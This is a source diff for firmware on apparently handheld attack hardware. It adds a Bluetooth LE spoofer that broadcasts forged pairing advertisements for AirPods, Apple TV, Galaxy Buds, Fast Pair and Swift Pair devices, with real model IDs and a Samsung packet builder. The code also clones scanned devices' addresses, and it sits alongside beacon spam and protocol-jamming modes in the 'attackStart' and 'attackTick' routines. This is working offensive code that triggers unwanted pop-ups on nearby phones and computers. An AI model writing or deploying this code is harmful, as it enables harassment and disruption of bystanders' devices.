@@ -99,7 +99,41 @@ const Param P_ANDROID[]  = {{"Interval", 20, 500, 10, 60, "ms", nullptr, 0}};
 const Param P_BLEBCN[]   = {{"Beacons", 1, 64, 4, 24, "", nullptr, 0},
                             {"Interval", 20, 500, 10, 80, "ms", nullptr, 0}};
 const Param P_BTALL[]    = {{"Interval", 20, 500, 10, 40, "ms", nullptr, 0}};
-const Param P_SPOOF[]    = {{"Interval", 20, 500, 10, 100, "ms", nullptr, 0}};
+// BLE spoofer device list, from SkullBreaker v2's Spoofer app: pick one and
+// that exact advertisement is sent (AirPods/Beats/Apple TV prompts are what
+// iOS reacts to; Galaxy/Fast Pair/Swift Pair cover Android and Windows).
+enum SpoofKind : uint8_t {
+  SPOOF_NEARBY, SPOOF_APPLE, SPOOF_APPLETV, SPOOF_SAMSUNG, SPOOF_SWIFT,
+  SPOOF_FASTPAIR, SPOOF_NAME
+};
+struct SpoofProfile { const char *name; SpoofKind kind; uint32_t model; };
+static const SpoofProfile SPOOF_PROFILES[] = {
+    {"Nearby device",     SPOOF_NEARBY,   0},
+    {"AirPods Pro",       SPOOF_APPLE,    0x0e},
+    {"AirPods Gen2",      SPOOF_APPLE,    0x0f},
+    {"AirPods Gen3",      SPOOF_APPLE,    0x13},
+    {"AirPods Max",       SPOOF_APPLE,    0x0a},
+    {"Beats Studio Pro",  SPOOF_APPLE,    0x17},
+    {"Apple TV Setup",    SPOOF_APPLETV,  0x01},
+    {"Apple TV Pair",     SPOOF_APPLETV,  0x06},
+    {"Apple TV New User", SPOOF_APPLETV,  0x20},
+    {"HomePod Setup",     SPOOF_APPLETV,  0x0b},
+    {"Galaxy Buds2",      SPOOF_SAMSUNG,  0x04},
+    {"Galaxy Watch",      SPOOF_SAMSUNG,  0x06},
+    {"Surface Buds",      SPOOF_SWIFT,    0},
+    {"Xbox Controller",   SPOOF_SWIFT,    1},
+    {"Pixel Buds A",      SPOOF_FASTPAIR, 0x8B66AB},
+    {"Galaxy S23 Ultra",  SPOOF_FASTPAIR, 0x0577B1},
+    {"Sony XM5",          SPOOF_FASTPAIR, 0x0E30C3},
+};
+constexpr int SPOOF_N = sizeof(SPOOF_PROFILES) / sizeof(SPOOF_PROFILES[0]);
+const char *SPOOF_NAMES[] = {
+    "Nearby device", "AirPods Pro", "AirPods Gen2", "AirPods Gen3", "AirPods Max",
+    "Beats Studio Pro", "Apple TV Setup", "Apple TV Pair", "Apple TV New User",
+    "HomePod Setup", "Galaxy Buds2", "Galaxy Watch", "Surface Buds",
+    "Xbox Controller", "Pixel Buds A", "Galaxy S23 Ultra", "Sony XM5"};
+const Param P_SPOOF[]    = {{"Device", 0, SPOOF_N - 1, 1, 0, "", CH(SPOOF_NAMES)},
+                            {"Interval", 200, 5000, 100, 1500, "ms", nullptr, 0}};
 // Protocol channel plans, taken from SkullBreaker v2's ProtoKill.
 static const uint8_t PROTO_BLE_ADV[] = {2, 26, 80};
 static const uint8_t PROTO_BLE_DATA[] = {
@@ -924,6 +958,15 @@ uint8_t buildNamedAdv(uint8_t *out, const char *name) {
   return (uint8_t)(5 + n);
 }
 
+uint8_t buildSamsungBuds(uint8_t *out, uint8_t variant) {
+  static const uint8_t base[13] = {0x1a,0xff,0x75,0x00,0x01,0x00,0x02,0x00,
+                                   0x01,0x04,0x00,0x03,0x00};
+  memcpy(out, base, 13);
+  out[9] = variant;
+  for (int i = 13; i < 27; ++i) out[i] = (uint8_t)esp_random();
+  return 27;
+}
+
 uint8_t buildBeaconSpam(uint8_t *out, int idx) {
   (void)idx;
   const char *base = SPAM_NAMES[esp_random() % SPAM_NAME_N];
@@ -1253,6 +1296,12 @@ void attackStart() {
     case 8: case 9: case 10: case 11: case 12: case 13: case 14:
       bleHostStart();
       bleAdvStop();
+      if (activeIdx == 14) {
+        char line[40];
+        snprintf(line, sizeof line, "spoof %s",
+                 SPOOF_NAMES[clampi(paramFind("Device", 0), 0, SPOOF_N - 1)]);
+        pushLog(line);
+      }
       break;
     case 15: {
       protoFill();
@@ -1452,22 +1501,37 @@ bool attackTick() {
       return true;
     }
     case 14: {
-      const uint32_t iv = (uint32_t)paramFind("nterval", 100);
+      // Interval is the identity hold: keep one address for this long so
+      // iOS lists the device (it ignores one-off advertisers).
+      const uint32_t iv = (uint32_t)paramFind("nterval", 1500);
       if (now - atkAt < iv) return false;
       atkAt = now;
-      if (!hasBle) { pushLog("(pick a BLE device)"); return true; }
-      char name[30];
-      snprintf(name, sizeof name, "%s", selBle.name[0] ? selBle.name : "BLE Device");
+      const int dev = paramFind("Device", 0);
       uint8_t d[31];
-      uint8_t n;
-      if (strstr(name, "AirPod") || strstr(name, "Beats")) {
-        // Advertise Apple continuity so the popup matches the cloned address.
-        const uint8_t model = (strstr(name, "Pro") ? 0x0e : 0x0f);
-        n = buildApplePacket(d, model, false);
+      uint8_t n = 0;
+      bool conn = true;
+      const uint8_t *addr = nullptr;
+      if (dev <= 0 || dev >= SPOOF_N) {          // clone a nearby device
+        if (!hasBle) { pushLog("(pick a BLE device)"); return true; }
+        char name[30];
+        snprintf(name, sizeof name, "%s", selBle.name[0] ? selBle.name : "BLE Device");
+        if (strstr(name, "AirPod") || strstr(name, "Beats"))
+          n = buildApplePacket(d, strstr(name, "Pro") ? 0x0e : 0x0f, false);
+        else
+          n = buildNamedAdv(d, name);
+        addr = selBle.address;
       } else {
-        n = buildNamedAdv(d, name);   // AirTag/Tile/etc. show by name
+        const SpoofProfile &p = SPOOF_PROFILES[dev];
+        switch (p.kind) {
+          case SPOOF_APPLE:   n = buildApplePacket(d, (uint8_t)p.model, false); conn = false; break;
+          case SPOOF_APPLETV: n = buildApplePacket(d, (uint8_t)p.model, true);  conn = false; break;
+          case SPOOF_SAMSUNG: n = buildSamsungBuds(d, (uint8_t)p.model);        conn = false; break;
+          case SPOOF_SWIFT:   n = buildSwiftPair(d, p.name);                    conn = true;  break;
+          case SPOOF_FASTPAIR:n = buildFastPair(d, p.model);                    conn = true;  break;
+          default:            n = buildNamedAdv(d, p.name);                     conn = true;  break;
+        }
       }
-      bleBurst(d, n, true, (uint16_t)iv, selBle.address);
+      if (n) bleBurst(d, n, conn, (uint16_t)iv, addr);
       return true;
     }
     case 15:
@@ -1598,7 +1662,10 @@ void drawRun() {
     snprintf(tg, sizeof tg, "%d targets", selCount);
     rd::textRight(fSmall(), 304, y + 1, tg, p.text3);
   } else if (spec->target == Tgt::BleDevice) {
-    rd::textRight(fSmall(), 304, y + 1, hasBle ? "BLE target" : "no target", p.text3);
+    if (activeIdx == 14 && paramFind("Device", 0) > 0)
+      rd::textRight(fSmall(), 304, y + 1, SPOOF_NAMES[paramFind("Device", 0)], p.text3);
+    else
+      rd::textRight(fSmall(), 304, y + 1, hasBle ? "BLE target" : "no target", p.text3);
   } else if (spec->target == Tgt::NrfAddr) {
     rd::textRight(fSmall(), 304, y + 1, hasNrf ? "dongle" : "no target", p.text3);
   }
@@ -1692,13 +1759,23 @@ void atkSelect() {
         } else {
           toggleSel(wifiAp(clampi(sel - 1, 0, n - 1)));
         }
-      } else if (spec->target == Tgt::BleDevice && sel < bleAdvertiserCount()) {
-        selBle = bleAdvertiserAt(sel);
-        hasBle = true;
-        bleSurveyStop();
-        stage = Stage::Config;
-        sel = 0;
-        top = 0;
+      } else if (spec->target == Tgt::BleDevice) {
+        const int bn = bleAdvertiserCount();
+        if (bn == 0) {
+          // Nothing heard: let the built-in device list (BLE spoofer) run
+          // without a scanned target.
+          bleSurveyStop();
+          stage = Stage::Config;
+          sel = 0;
+          top = 0;
+        } else if (sel < bn) {
+          selBle = bleAdvertiserAt(sel);
+          hasBle = true;
+          bleSurveyStop();
+          stage = Stage::Config;
+          sel = 0;
+          top = 0;
+        }
       } else if (spec->target == Tgt::NrfAddr && sel < nrfAddrCount) {
         memcpy(selNrf, nrfAddrs[sel], 5);
         hasNrf = true;
